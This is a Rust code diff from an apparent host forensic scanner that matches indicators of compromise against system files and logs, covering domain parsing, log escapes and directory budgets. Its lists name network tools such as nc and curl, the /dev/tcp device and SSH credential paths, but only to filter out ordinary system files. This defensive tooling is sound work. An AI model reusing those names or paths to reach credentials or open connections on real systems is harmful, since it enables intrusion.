+                () if UNITS.contains(&end) => Some(A_UNIT),
+                () if PAPERS.contains(&end) || package => Some(A_PAPER),
+                () => None,
+            };
+            let taken = match ordinary {
+                Some(MANY_HAVE_IT) => how.sure || how.only,
+                Some(_) => how.sure || how.alone || how.named && top,
+                None => FILES.contains(&end) || how.alone && !top && letters(stem) && letters(end) && end.bytes().all(|b| b.is_ascii_alphanumeric()),
+            };
+            if taken {
                 self.add(Kind::Name, h);
                 // evil[.]sh can be a site as well
-                if !how.sure || !top {
+                if !(how.sure || how.named) || !top {
                     return false;
                 }
-            } else if !how.sure && let Some(why) = [(FILES, MANY_HAVE_IT), (PAPERS, A_PAPER), (UNITS, A_UNIT)].iter().find(|(v, _)| v.contains(&end)).map(|(_, why)| *why) {
+            } else if let Some(why) = ordinary {
                 self.leave(h, why);
                 return false;
             }
         }
-        if !d.is_ascii() {
-            if how.sure || how.scheme {
-                self.leave(h, NOT_ASCII);
-            }
+        // (.evil.example: it and all below it)
+        let d = d.trim_start_matches('.').to_string();
+        let labels: Vec<&str> = d.split('.').collect();
+        let good = d.len() <= 253 && labels.len() > 1 && labels.iter().all(|l| !l.is_empty() && l.len() <= 63 && !l.starts_with('-') && !l.ends_with('-') && l.chars().all(|c| c.is_alphanumeric() || c == '-' || c == '_'));
+        if !good || end.chars().count() < 2 || !(end.chars().all(char::is_alphabetic) || end.starts_with("xn--")) {
             return false;
         }
-        let labels: Vec<&str> = d.split('.').collect();
-        let good = d.len() <= 253 && labels.iter().all(|l| !l.is_empty() && l.len() <= 63 && !l.starts_with('-') && !l.ends_with('-') && l.bytes().all(|b| b.is_ascii_alphanumeric() || b"-_".contains(&b)));
-        if !good || end.len() < 2 || !(end.bytes().all(|b| b.is_ascii_alphabetic()) || end.starts_with("xn--")) {
-            return false;
+        let by_itself = how.alone || how.named || how.port;
+        if !d.is_ascii() {
+            let taken = how.sure || how.scheme || by_itself;
+            if taken || top {
+                self.leave(h, NOT_ASCII);
+            }
+            if taken {
+                self.add(Kind::Domain, d);
+            }
+            return taken;
         }
         if !how.sure && !how.scheme && (!top || COMMON_FILES.contains(&d.as_str())) {
             return false;
@@ -468,20 +730,19 @@ impl Wanted {
             // e.g, the start of a sentence after a full stop without a space, org.freedesktop.login, and the
             // parts of a program
             let mixed = end_as_written.contains(char::is_uppercase) && end_as_written.contains(char::is_lowercase);
-            if labels[0].len() < 2 || mixed || NO_SITES.contains(&d.as_str()) || TURNED.contains(&labels[0]) && (labels.len() > 2 || labels[0].starts_with('j')) {
-                return false;
-            }
-            if !how.alone && !how.port && labels[0] != "www" && end.len() > 2 && !TOP_IN_TEXT.contains(&end) && !TOP_ELSEWHERE.contains(&end) {
+            let turned = TURNED.contains(&labels[0]) && (labels.len() > 2 || labels[0].starts_with('j'));
+            let word = labels[0] != "www" && end.len() > 2 && !TOP_IN_TEXT.contains(&end) && !TOP_ELSEWHERE.contains(&end);
+            if how.odd || !by_itself && (labels.len() == 2 && labels[0].len() < 2 || mixed || NO_SITES.contains(&d.as_str()) || turned || word) {
                 self.leave(d, MAYBE_A_SITE);
                 return false;
             }
         }
         let below = |v: &[&str]| v.iter().any(|s| d == *s || d.strip_suffix(s).is_some_and(|r| r.ends_with('.')));
-        if !how.sure && below(REFERENCES) {
+        if !how.sure && !how.only && below(REFERENCES) {
             self.leave(d, A_REFERENCE);
             return false;
         }
-        if SHARED.contains(&d.trim_start_matches("www.")) {
+        if (how.path || !how.only) && SHARED.contains(&d.trim_start_matches("www.")) {
             if !how.path {
                 self.leave(d, EVERYBODY_USES_IT);
             }
@@ -496,6 +757,7 @@ impl Wanted {
 /// makes, the accounts, the shells and the tools, and the files each home and each log directory has.
 fn on_every_system(p: &str) -> bool {
     const DIRECTORIES: &[&str] = &[
+        "/", "/bin", "/boot", "/dev", "/etc", "/home", "/lib", "/lib64", "/media", "/mnt", "/opt", "/proc", "/root", "/run", "/sbin", "/srv", "/sys", "/tmp", "/usr", "/var",
         "/usr/bin", "/usr/sbin", "/usr/lib", "/usr/lib64", "/usr/libexec", "/usr/include", "/usr/share", "/usr/share/doc", "/usr/src", "/usr/local", "/usr/local/bin", "/usr/local/sbin", "/usr/local/lib", "/usr/local/etc", "/usr/local/share", "/lib/modules", "/usr/lib/modules", "/var/log", "/var/log/journal", "/var/log/audit", "/var/tmp", "/var/lib", "/var/run", "/var/spool", "/var/spool/cron", "/var/cache", "/var/mail", "/var/www", "/var/www/html", "/run/user", "/run/systemd", "/dev/shm",
         "/etc/apt", "/etc/cron.d", "/etc/cron.hourly", "/etc/cron.daily", "/etc/cron.weekly", "/etc/cron.monthly", "/etc/default", "/etc/init.d", "/etc/ld.so.conf.d", "/etc/modprobe.d", "/etc/pam.d", "/etc/profile.d", "/etc/skel", "/etc/ssh", "/etc/ssl", "/etc/sudoers.d", "/etc/sysctl.d", "/etc/systemd", "/etc/systemd/system", "/etc/udev/rules.d", "/lib/systemd/system", "/usr/lib/systemd/system", "/root/.ssh",
     ];
@@ -505,7 +767,7 @@ fn on_every_system(p: &str) -> bool {
     ];
     const DEVICES: &[&str] = &["null", "zero", "full", "random", "urandom", "console", "stdin", "stdout", "stderr", "fd", "ptmx", "pts", "tcp", "udp", "mem", "kmem", "kmsg", "log", "mapper", "disk", "net", "fuse", "kvm", "input", "cdrom", "watchdog"];
     const PROGRAMS: &[&str] = &["env", "zsh", "cat", "cp", "mv", "rm", "chmod", "chown", "touch", "mkdir", "grep", "sed", "awk", "tar", "gzip", "base64", "id", "whoami", "uname", "hostname", "python", "python3", "perl", "curl", "wget", "nc", "openssl", "useradd", "usermod", "nohup", "sleep", "true", "false"];
-    const IN_HOMES: &[&str] = &[".bashrc", ".bash_profile", ".bash_history", ".bash_logout", ".profile", ".zshrc", ".zsh_history", ".ssh/authorized_keys", ".ssh/known_hosts", ".ssh/config"];
+    const IN_HOMES: &[&str] = &[".bashrc", ".bash_profile", ".bash_history", ".bash_logout", ".profile", ".zshrc", ".zsh_history", ".ssh", ".ssh/authorized_keys", ".ssh/known_hosts", ".ssh/config", ".cache", ".config", ".config/autostart", ".config/systemd", ".config/systemd/user", ".local", ".local/bin", ".local/share"];
     if DIRECTORIES.contains(&p) || THESE.contains(&p) || p.starts_with("/proc/") || p.starts_with("/sys/") {
         return true;
     }
@@ -516,36 +778,27 @@ fn on_every_system(p: &str) -> bool {
     if let Some(n) = ["/usr/bin/", "/usr/sbin/", "/bin/", "/sbin/"].iter().find_map(|d| p.strip_prefix(d)) {
         return PROGRAMS.contains(&n) || crate::sys::pkgverify::TOOLS.contains(&n);
     }
-    let home = p.strip_prefix("/root/").or_else(|| p.strip_prefix("/home/")?.split_once('/').map(|(_, r)| r));
+    let home = p.strip_prefix("/root/").or_else(|| p.strip_prefix("~/")).or_else(|| p.strip_prefix("/home/")?.split_once('/').map(|(_, r)| r));
     home.is_some_and(|r| IN_HOMES.contains(&r))
 }
 
-/// Take what an installed package brought out of the list: a file that belongs on this machine, or a name
-/// that a package gives to one of its files. A trojan in its place is found by comparing it with the package
-/// (`investigate file`, Kernel › Rootkit scan), not by its being there.
-fn leave_installed(ctx: &Ctx, want: &mut Wanted) {
-    let of = |k: Kind| want.list.iter().filter(move |i| i.kind == k);
-    let names: HashMap<String, &Indicator> = of(Kind::Name).map(|i| (i.value.to_ascii_lowercase(), i)).collect();
-    if names.is_empty() && of(Kind::Path).next().is_none() {
-        return;
+/// The file names among the indicators that a package gives to one of its files here: (name in lower case,
+/// the package). Such a name stands in texts for the package's own reasons.
+fn names_of_packages(ctx: &Ctx, list: &BTreeSet<Indicator>) -> HashMap<String, String> {
+    let names: HashSet<String> = list.iter().filter(|i| i.kind == Kind::Name).map(|i| i.value.to_ascii_lowercase()).collect();
+    if names.is_empty() {
+        return HashMap::new();
     }
-    let Some(db) = crate::sys::pkgverify::owner_db(ctx) else { return };
-    let mut out: BTreeMap<Indicator, String> = BTreeMap::new();
-    for i in of(Kind::Path) {
-        if let Some(pkg) = crate::sys::pkgverify::aliases(&i.value).iter().find_map(|a| db.get(a)) {
-            out.insert(i.clone(), format!("the package {} installed it", sanitize(pkg)));
-        }
-    }
-    for (path, pkg) in db.iter().filter(|_| !names.is_empty()) {
-        let name = path.rsplit('/').next().unwrap_or("");
-        if let Some(i) = names.get(&name.to_ascii_lowercase()) {
-            out.insert((*i).clone(), format!("the package {} has a file of this name: give the whole path to look for one", sanitize(pkg)));
-        }
-    }
-    for (i, why) in out {
-        want.list.remove(&i);
-        want.leave(i.value, &why);
-    }
+    let theirs = ctx.owners().into_iter().flatten().map(|(path, pkg)| (path.rsplit('/').next().unwrap_or("").to_ascii_lowercase(), pkg));
+    theirs.filter(|(name, _)| names.contains(name)).map(|(name, pkg)| (name, sanitize(pkg))).collect()
+}
+
+/// The package that installed what is at PATH, by any of the names it goes by: /usr/sbin/visudo is on record as
+/// /usr/bin/visudo where the one directory is a link to the other. A link that somebody put beside the
+/// package's file isn't the package's.
+fn package_of(ctx: &Ctx, path: &str) -> Option<String> {
+    let db = ctx.owners()?;
+    super::file::names_of(&ctx.root, path).iter().find_map(|n| db.get(n)).map(|p| sanitize(p))
 }
 
 // ------------------------------------------------------------------------------- is it in a line
@@ -559,6 +812,12 @@ fn network(net: &str) -> Option<Network> {
     Some((a.parse().ok()?, n.parse().ok()?))
 }
 
+/// Whether an address is one that somebody can have: 2000::/3 is what is given out, fc00::/7 what networks use
+/// inside. The rest of IPv6 only reads like one.
+fn given_out(ip: IpAddr) -> bool {
+    match ip { IpAddr::V4(_) => true, IpAddr::V6(a) => a.to_ipv4_mapped().is_some() || a.segments()[0] >> 13 == 1 || a.segments()[0] >> 9 == 0x7e }
+}
+
 /// Whether `ip` is in a network.
 fn in_network(ip: IpAddr, net: Network) -> bool {
     match (ip, net) {
@@ -568,12 +827,45 @@ fn in_network(ip: IpAddr, net: Network) -> bool {
     }
 }
 
+/// Whether what stands in front of a word ends in an escape, as web logs write a character: %2F, \x22. Its last
+/// letter isn't the first one of the word.
+fn escaped(before: &[u8]) -> bool {
+    let hex = |b: &[u8]| b.iter().all(u8::is_ascii_hexdigit);
+    before.last_chunk::<3>().is_some_and(|b| b[0] == b'%' && hex(&b[1..])) || before.last_chunk::<4>().is_some_and(|b| b.starts_with(b"\\x") && hex(&b[2..]))
+}
+
+/// A line without the colours a program gave it (ESC [32m): the last letter of one would be the first of the
+/// word behind it.
+fn without_colours(l: &str) -> std::borrow::Cow<'_, str> {
+    if !l.contains("\x1b[") {
+        return l.into();
+    }
+    let mut parts = l.split("\x1b[");
+    let mut out = parts.next().unwrap_or("").to_string();
+    for p in parts {
+        let end = p.trim_start_matches(|c: char| c.is_ascii_digit() || c == ';' || c == ':');
+        out.push_str(end.strip_prefix('m').unwrap_or(p));
+    }
+    out.into()
+}
+
 /// The addresses in a line, for comparing with networks and whole addresses (203.0.113.9 isn't in
 /// 203.0.113.99). What stands before one can be made of the same letters ("src:203.0.113.9:443" is
 /// c:203.0.113.9:443 here), so every part between colons is tried; an IPv4 address written as IPv6
 /// (::ffff:203.0.113.9) is the IPv4 address.
 fn addresses(l: &str) -> Vec<IpAddr> {
     let mut out: Vec<IpAddr> = Vec::new();
+    let mut l = std::borrow::Cow::from(l);
+    if l.contains(['%', '\\']) {
+        // (%2F203.0.113.9)
+        let mut b = l.as_bytes().to_vec();
+        for i in 3..=b.len() {
+            if escaped(&b[..i]) {
+                b[i - 3..i].fill(b' ');
+            }
+        }
+        l = String::from_utf8_lossy(&b).into_owned().into();
+    }
     for w in l.split(|c: char| !(c.is_ascii_hexdigit() || c == '.' || c == ':')).filter(|w| w.len() > 2 && (w.contains('.') || w.matches(':').count() > 1)) {
         let w = w.trim_matches('.');
         let mut take = |t: &str| {
@@ -673,31 +965,55 @@ struct Texts {
     /// By those four bytes. The ones that the fewest others have are taken, as many start alike (http://,
     /// www., 203.).
     by: Vec<Vec<Needle>>,
+    /// A bit for each of them that has any: small enough to stay next to the processor, for all the bytes of
+    /// a text that are nothing.
+    some: [u64; 1024],
+    /// Only every so many-th place of a text is looked at: of a few long ones each is known by as many of its
+    /// fours, one of which then stands at such a place.
+    step: usize,
     ips: HashMap<IpAddr, usize>,
     networks: Vec<(Network, usize)>,
-    /// One of them can be written in several ways (a network, an IPv6 address): only reading the lines
-    /// says.
+    /// One of them has no four bytes that always stand in it (10.64.0.0/10): only reading the lines says.
     any: bool,
 }
 
 /// Four bytes, upper and lower case taken alike, as a number below 65536.
 fn key(four: &[u8]) -> usize {
-    (four.iter().fold(0u32, |n, c| n << 8 | u32::from(c.to_ascii_lowercase())).wrapping_mul(0x9e37_79b1) >> 16) as usize
+    let n = four.first_chunk().map_or(0, |b| u32::from_le_bytes(*b));
+    ((n | 0x2020_2020).wrapping_mul(0x9e37_79b1) >> 16) as usize
 }
 
 impl Texts {
     fn of(list: Vec<Indicator>) -> Texts {
-        let mut t = Texts { list, by: Vec::new(), ips: HashMap::new(), networks: Vec::new(), any: false };
+        let mut t = Texts { list, by: Vec::new(), some: [0; 1024], step: 1, ips: HashMap::new(), networks: Vec::new(), any: false };
         t.by.resize_with(1 << 16, Vec::new);
+        let mut needles = Vec::new();
         for (of, i) in t.list.iter().enumerate() {
-            let text = i.value.to_ascii_lowercase().into_bytes();
+            // (~/x/y stands in a text as /home/al/x/y, $HOME/x/y and so on)
+            let mut text = i.value.strip_prefix('~').unwrap_or(&i.value).to_ascii_lowercase();
             let ip = i.value.parse::<IpAddr>().ok().filter(|_| i.kind == Kind::Ip);
             t.ips.extend(ip.map(|a| (a, of)));
-            t.networks.extend(network(&i.value).filter(|_| i.kind == Kind::Network).map(|n| (n, of)));
-            let four = text.windows(4).map(key).enumerate().min_by_key(|(_, k)| t.by[*k].len());
-            match four {
-                Some((from, k)) if i.kind != Kind::Network && !ip.is_some_and(|a| a.is_ipv6()) => t.by[k].push(Needle { text, from, of }),
-                _ => t.any = true,
+            if let Some((a, n)) = ip.filter(IpAddr::is_ipv6).map(|a| (a, 128)).or_else(|| network(&i.value).filter(|_| i.kind == Kind::Network)) {
+                t.networks.extend((i.kind == Kind::Network).then_some(((a, n), of)));
+                // these can be written in many ways, but all start alike
+                text = match a {
+                    IpAddr::V4(a) => a.octets().iter().take((n / 8).min(3) as usize).map(|o| format!("{o}.")).collect(),
+                    IpAddr::V6(a) => format!("{:x}:", a.segments()[0]),
+                };
+            }
+            if text.len() < 4 { t.any = true } else { needles.push((text.into_bytes(), of)) }
+        }
+        if needles.len() < 1000 {
+            t.step = needles.iter().map(|(n, _)| n.len() - 3).min().unwrap_or(1).min(8);
+        }
+        for (text, of) in needles {
+            let mut fours: Vec<(usize, usize)> = text.windows(4).map(key).enumerate().collect();
+            if t.step == 1 {
+                fours.sort_by_key(|(_, k)| t.by[*k].len());
+            }
+            for (from, k) in fours.into_iter().take(t.step) {
+                t.some[k / 64] |= 1 << (k % 64);
+                t.by[k].push(Needle { text: text.clone(), from, of });
             }
         }
         t
@@ -710,8 +1026,8 @@ impl Texts {
 
     /// Where `hay` holds one: (which, from, to).
     fn all_in<'a>(&'a self, hay: &'a [u8]) -> impl Iterator<Item = (usize, usize, usize)> + 'a {
-        hay.windows(4).enumerate().flat_map(move |(at, w)| {
-            self.by[key(w)].iter().filter_map(move |n| {
+        hay.windows(4).enumerate().step_by(self.step).map(|(at, w)| (at, key(w))).filter(|(_, k)| self.some[k / 64] >> (k % 64) & 1 == 1).flat_map(move |(at, k)| {
+            self.by[k].iter().filter_map(move |n| {
                 let start = at.checked_sub(n.from)?;
                 let end = start + n.text.len();
                 hay.get(start..end)?.eq_ignore_ascii_case(&n.text).then_some((n.of, start, end))
@@ -735,7 +1051,7 @@ impl Texts {
         let part = |c: char| c.is_ascii_alphanumeric() || c == '-' || c == '_';
         for (of, from, to) in self.all_in(l.as_bytes()) {
             let (Some(before), Some(after)) = (l.get(..from), l.get(to..)) else { continue };
-            let starts = !before.ends_with(part);
+            let starts = !before.ends_with(part) || escaped(before.as_bytes()) || self.list[of].value.starts_with('~');
             let whole = match self.list[of].kind {
                 // evil.example is in x.evil.example, not in notevil.example or evil.example.org
                 Kind::Domain | Kind::Name | Kind::Path => starts && !after.starts_with(part) && !after.strip_prefix('.').is_some_and(|r| r.starts_with(|c: char| c.is_ascii_alphanumeric())),
@@ -754,25 +1070,55 @@ impl Texts {
 
 // ------------------------------------------------------------------------------- where
 
-/// The directories whose files are compared: where programs are put, by the system and by others. The homes
-/// are added.
-const PLACES: &[&str] = &["/usr/bin", "/usr/sbin", "/bin", "/sbin", "/usr/libexec", "/usr/local", "/etc", "/boot", "/var/spool/cron", "/root", "/opt", "/srv", "/var/www", "/run/user", "/dev/shm", "/var/tmp", "/tmp"];
-/// Those whose files are searched for text: settings, start-up entries, logs. The homes' hidden files are
-/// added.
-const TEXTS: &[&str] = &["/var/log", "/etc", "/var/spool/cron", "/usr/lib/systemd/system", "/usr/local", "/opt", "/srv", "/var/www", "/dev/shm", "/var/tmp", "/tmp"];
+/// What is looked at in the files of a place.
+#[derive(Clone, Copy, Debug, PartialEq)]
+enum Look {
+    /// Names and checksums: programs, and what belongs to them.
+    Programs,
+    /// The text as well: settings, start-up entries, and what people put there themselves.
+    Both,
+    /// Names and text: the system's logs.
+    Logs,
+    /// Names and checksums, and the text of the hidden files right in it.
+    Home,
+    /// Names and checksums of the files right in it, and nothing below.
+    Top,
+}
+
+/// The places, in their order. The homes come where /root and /home are. A directory that two places have
+/// (/bin is /usr/bin on most systems) counts in the first, so what has text comes before what is around it.
+const PLACES: &[(&str, Look)] = &[
+    ("/usr/bin", Look::Programs), ("/usr/sbin", Look::Programs), ("/bin", Look::Programs), ("/sbin", Look::Programs),
+    ("/usr/lib/systemd/system", Look::Both), ("/usr/lib/systemd/user", Look::Both), ("/usr/lib/modules", Look::Programs), ("/usr/lib", Look::Programs), ("/usr/lib64", Look::Programs), ("/lib", Look::Programs), ("/lib64", Look::Programs), ("/usr/libexec", Look::Programs), ("/usr/games", Look::Programs),
+    ("/usr/local", Look::Both), ("/etc", Look::Both), ("/boot", Look::Programs), ("/var/spool/cron", Look::Both), ("/var/log", Look::Logs), ("/opt", Look::Both), ("/srv", Look::Both), ("/var/www", Look::Both),
+    ("/root", Look::Home), ("/run/user", Look::Programs), ("/dev/shm", Look::Both), ("/var/tmp", Look::Both), ("/tmp", Look::Both), ("/home", Look::Programs),
+    ("/usr/share", Look::Programs), ("/var/lib", Look::Programs), ("/", Look::Top),
+];
+/// Those where anybody can make a link; the homes are too.
+const ANYBODY_S: &[&str] = &["/home", "/run/user", "/dev/shm", "/var/tmp", "/tmp"];
 /// What of a home is searched for text, besides the hidden files right in it.
 const HOME_TEXTS: &[&str] = &[".ssh", ".config/systemd", ".config/autostart", ".local/share/fish"];
+/// What the answer calls them.
+const HOMES: &str = "the homes";
 
 /// The share of one place: so many names looked at, and so many bytes read. Every place has its own, as
 /// anybody can fill some of them. (The tests fill theirs.)
 const NAMES: usize = if cfg!(test) { 500 } else { 60_000 };
 const BYTES: u64 = if cfg!(test) { 1 << 20 } else { 8 << 30 };
+/// The two that packages fill, and nobody else, have more names than that on an ordinary desktop.
+const OF_PACKAGES: &[&str] = &["/usr/lib", "/usr/share"];
 /// The homes together have those of four places, and each an equal part, but never fewer names than this.
 const HOME_NAMES: usize = NAMES / 30;
 /// The largest file hashed: a longer one is no program, and is named as left out.
 const FILE_MAX: u64 = 1 << 30;
+/// The longest text read that isn't a log: a longer one is data, and is named as left out.
+const TEXT_MAX: u64 = 32 << 20;
+/// How much of a file is read at once. Most have no more.
+const PIECE: usize = 64 << 10;
 /// How much of a text is looked at in one go.
-const BLOCK: usize = if cfg!(test) { 64 << 10 } else { 4 << 20 };
+const BLOCK: usize = if cfg!(test) { 64 << 10 } else { 1 << 20 };
+/// So many files are read at the same time: that is mostly waiting for the disk, not work for a processor.
+const READERS: usize = 16;
 /// The most finds listed.
 const FINDS: usize = 2000;
 
@@ -782,34 +1128,49 @@ struct Missed {
     /// Places that were cut, and where.
     cut: Vec<String>,
     /// How many files and directories couldn't be read, and the first one with the reason.
-    unread: usize,
-    first: String,
+    unread: (usize, String),
+    /// Texts longer than [`TEXT_MAX`].
+    long: (usize, String),
+    /// Links that anybody can make and that lead out of every place.
+    links: (usize, String),
 }
 
 impl Missed {
     /// Something that couldn't be read. What isn't there, or has gone since it was listed, is nothing to look
     /// at.
     fn unread(&mut self, what: String, e: &io::Error) {
-        if matches!(e.raw_os_error(), Some(libc::ENOENT | libc::ENOTDIR | libc::ESRCH)) {
-            return;
+        if !matches!(e.raw_os_error(), Some(libc::ENOENT | libc::ENOTDIR | libc::ESRCH)) {
+            Missed::one(&mut self.unread, || format!("{what}: {}", crate::util::plain_io(&e.to_string())));
         }
-        self.unread += 1;
-        if self.first.is_empty() {
-            self.first = format!("{what}: {}", crate::util::plain_io(&e.to_string()));
+    }
+
+    /// One more of a kind; the first is named.
+    fn one(kind: &mut (usize, String), what: impl Fn() -> String) {
+        kind.0 += 1;
+        if kind.0 == 1 {
+            kind.1 = what();
         }
     }
 
     fn told(self) -> Vec<String> {
-        let unread = (self.unread > 0).then(|| if self.unread == 1 { self.first } else { format!("{} files and directories that couldn't be read (the first: {})", self.unread, self.first) });
-        self.cut.into_iter().chain(unread).collect()
+        let kinds = [
+            (self.unread, "", "files and directories that couldn't be read"),
+            (self.long, ": a text longer than 32 MiB outside /var/log", "texts longer than 32 MiB outside /var/log"),
+            (self.links, ": a link that isn't followed", "links in homes and temporary directories that aren't followed"),
+        ];
+        let kinds = kinds.into_iter().filter(|((n, _), ..)| *n > 0).map(|((n, first), one, many)| if n == 1 { first + one } else { format!("{n} {many} (the first: {first})") });
+        self.cut.into_iter().chain(kinds).collect()
     }
 }
 
 /// A place and its share.
 struct Place {
+    /// What the answer calls it.
+    name: &'static str,
     dir: PathBuf,
-    /// It holds the system's logs.
-    log: bool,
+    look: Look,
+    /// Where its links may lead: anybody can make links in a home or in /tmp.
+    within: Option<PathBuf>,
     names: usize,
     /// The bytes it had, and those that are left.
     most: u64,
@@ -818,12 +1179,30 @@ struct Place {
     over: AtomicUsize,
 }
 
+/// A file that has to be read.
+struct Entry {
+    len: u64,
+    /// Its device and inode.
+    id: (u64, u64),
+    path: PathBuf,
+    /// For its text too.
+    text: bool,
+}
+
 impl Place {
-    /// The place `dir`, with one of `part` equal parts of a share. Where it is a link, as /srv and /var/log are
-    /// to another disk, it is what that leads to.
-    fn new(root: &Root, dir: PathBuf, part: usize) -> Place {
+    /// The place `dir`, with one of `part` equal parts of a share.
+    fn new(name: &'static str, dir: PathBuf, look: Look, part: usize, within: Option<PathBuf>) -> Place {
         let most = BYTES / part as u64;
-        Place { log: dir == root.p("/var/log"), dir: behind(root, &dir).unwrap_or(dir), names: (NAMES / part).max(HOME_NAMES), most, bytes: AtomicU64::new(most), over: AtomicUsize::new(0) }
+        Place { name, dir, look, within, names: (NAMES / part).max(HOME_NAMES), most, bytes: AtomicU64::new(most), over: AtomicUsize::new(0) }
+    }
+
+    /// Whether a file of it is read for its text.
+    fn has_text(&self, p: &Path) -> bool {
+        match self.look {
+            Look::Both | Look::Logs => true,
+            Look::Home => p.parent() == Some(&self.dir) && p.file_name().is_some_and(|n| n.as_bytes().starts_with(b".")),
+            Look::Programs | Look::Top => false,
+        }
     }
 
     /// Take `n` bytes from its share, if it has them.
@@ -842,100 +1221,53 @@ impl Place {
         }
         had
     }
-
-    /// Its regular files with something in them, the smallest first, so that a few large ones don't use up
-    /// its share. Of what is left out it is what lies deepest. `each` sees every name; a file with several
-    /// is in the list once, and so is a directory that two places have (`seen`).
-    fn files(&self, root: &Root, seen: &mut HashSet<(u64, u64)>, missed: &mut Missed, each: &mut dyn FnMut(&Path)) -> Vec<(u64, PathBuf)> {
-        // the names' own length counts too: a path can have 4096 bytes
-        const HELD: usize = 64 << 20;
-        let (mut out, mut n, mut held) = (Vec::new(), 0, 0);
-        let mut todo = VecDeque::from([self.dir.clone()]);
-        'walk: while let Some(dir) = todo.pop_front() {
-            let m = match std::fs::symlink_metadata(&dir) {
-                Ok(m) => m,
-                Err(e) => {
-                    missed.unread(shown(root, &dir), &e);
-                    continue;
-                }
-            };
-            // (one that leads nowhere hides nothing)
-            if m.is_symlink() && dir.exists() {
-                missed.cut.push(format!("{}: a link that isn't followed", shown(root, &dir)));
-            }
-            if !m.is_dir() || !seen.insert((m.dev(), m.ino())) {
-                continue;
-            }
-            let list = match std::fs::read_dir(&dir) {
-                Ok(l) => l,
-                Err(e) => {
-                    missed.unread(shown(root, &dir), &e);
-                    continue;
-                }
-            };
-            for e in list {
-                if n >= self.names || held >= HELD {
-                    missed.cut.push(format!("{}: only the first {n} names", shown(root, &self.dir)));
-                    break 'walk;
-                }
-                n += 1;
-                let (p, m) = match e.and_then(|e| Ok((e.path(), e.metadata()?))) {
-                    Ok(x) => x,
-                    Err(e) => {
-                        missed.unread(format!("something in {}", shown(root, &dir)), &e);
-                        continue;
-                    }
-                };
-                held += p.as_os_str().len();
-                if m.is_dir() {
-                    todo.push_back(p);
-                } else if m.is_file() {
-                    each(&p);
-                    if m.len() > 0 && (m.nlink() < 2 || seen.insert((m.dev(), m.ino()))) {
-                        out.push((m.len(), p));
-                    }
-                }
-            }
-        }
-        out.sort();
-        out
-    }
-
-    /// The hidden files right in it.
-    fn hidden(&self, root: &Root, missed: &mut Missed) -> Vec<(u64, PathBuf)> {
-        let list = match std::fs::read_dir(&self.dir) {
-            Ok(l) => l,
-            Err(e) => {
-                missed.unread(shown(root, &self.dir), &e);
-                return Vec::new();
-            }
-        };
-        let mut out: Vec<(u64, PathBuf)> = list.flatten().filter(|e| e.file_name().as_bytes().starts_with(b".")).filter_map(|e| Some((e.metadata().ok().filter(|m| m.is_file() && m.len() > 0)?.len(), e.path()))).take(self.names + 1).collect();
-        if out.len() > self.names {
-            missed.cut.push(format!("{}: only {} of its hidden files", shown(root, &self.dir), self.names));
-            out.pop();
-        }
-        out.sort();
-        out
-    }
-
-    /// Say what it had no share left for.
-    fn close(self, root: &Root, missed: &mut Missed) {
-        let over = self.over.into_inner();
-        if over > 0 {
-            missed.cut.push(format!("{}: {over} file{}, past the {} read there", shown(root, &self.dir), if over == 1 { "" } else { "s" }, fmt_bytes(self.most)));
-        }
-    }
 }
 
-/// The directory behind a name, the links on the way followed; not the whole system, nor what the kernel
-/// makes up.
-fn behind(root: &Root, p: &Path) -> Option<PathBuf> {
-    let at = std::fs::canonicalize(p).ok().filter(|c| c.is_dir())?;
+/// Every place, and the links to a home's settings that lead out of the home, with what they lead to: the home's
+/// owner made them. Where a place itself is a link, as /srv and /var/log are to another disk, it is what that
+/// leads to.
+fn places(root: &Root, homes: &[PathBuf]) -> (Vec<Place>, Vec<(PathBuf, Option<PathBuf>)>) {
+    let (mut v, mut out) = (Vec::new(), Vec::new());
+    let part = homes.len().div_ceil(4).max(1);
+    let of_root = behind(root, &root.p("/root"));
+    for (name, look) in PLACES {
+        for h in homes.iter().filter(|h| (*name == "/root" || *name == "/home") && (Some(*h) == of_root.as_ref()) == (*name == "/root")) {
+            let (part, within) = if *name == "/root" { (1, None) } else { (part, Some(h.clone())) };
+            for d in HOME_TEXTS {
+                let p = h.join(d);
+                match real(root, &p) {
+                    Some(at) if within.is_none() || at.starts_with(h) => v.push(Place::new(HOMES, at, Look::Both, part, within.clone())),
+                    at if p.exists() => out.push((p, at)),
+                    _ => {}
+                }
+            }
+            v.push(Place::new(HOMES, h.clone(), Look::Home, part, within));
+        }
+        if *name == "/" {
+            v.push(Place::new("right in /", root.0.clone(), *look, 1, None));
+        } else if *look != Look::Home {
+            let dir = behind(root, &root.p(name)).unwrap_or_else(|| root.p(name));
+            let within = ANYBODY_S.contains(name).then(|| dir.clone());
+            let mut p = Place::new(name, dir, *look, 1, within);
+            p.names *= if OF_PACKAGES.contains(name) { 4 } else { 1 };
+            v.push(p);
+        }
+    }
+    (v, out)
+}
+
+/// What is behind a name, the links on the way followed; not the whole system, nor what the kernel makes up.
+fn real(root: &Root, p: &Path) -> Option<PathBuf> {
+    let at = std::fs::canonicalize(p).ok()?;
     let base = std::fs::canonicalize(&root.0).ok()?;
     let part = at.strip_prefix(&base).ok()?;
     let whole = part.as_os_str().is_empty() || ["proc", "sys"].iter().any(|d| part.starts_with(d));
     (!whole).then(|| root.0.join(part))
+}
+
+/// [`real`], if it is a directory.
+fn behind(root: &Root, p: &Path) -> Option<PathBuf> {
+    real(root, p).filter(|d| d.is_dir())
 }
 
 /// The homes, as they are named on the disk: everything in /home, and the accounts' that are elsewhere.
@@ -945,46 +1277,133 @@ pub(super) fn homes(root: &Root) -> Vec<PathBuf> {
     v.into_iter().collect()
 }
 
-/// What `r` gives, in blocks of whole lines of up to [`BLOCK`] bytes, until `each` says that it is enough.
-fn blocks(r: &mut dyn Read, each: &mut dyn FnMut(&[u8]) -> bool) -> io::Result<()> {
-    let mut b = Vec::new();
-    loop {
-        let had = b.len();
-        (&mut *r).take((BLOCK - had) as u64).read_to_end(&mut b)?;
-        if b.len() < BLOCK {
-            if !b.is_empty() {
-                each(&b);
+// ------------------------------------------------------------------------------- reading
+
+/// Puts what comes in pieces together to blocks of whole lines, of up to [`BLOCK`] bytes.
+#[derive(Default)]
+struct Blocks(Vec<u8>);
+
+impl Blocks {
+    fn add(&mut self, mut piece: &[u8], each: &mut dyn FnMut(&[u8])) {
+        loop {
+            let n = piece.len().min(BLOCK - self.0.len());
+            self.0.extend_from_slice(&piece[..n]);
+            piece = &piece[n..];
+            if self.0.len() < BLOCK {
+                return;
             }
-            return Ok(());
+            // of a line longer than a block the end is seen again with the next one, so that nothing falls
+            // between the two
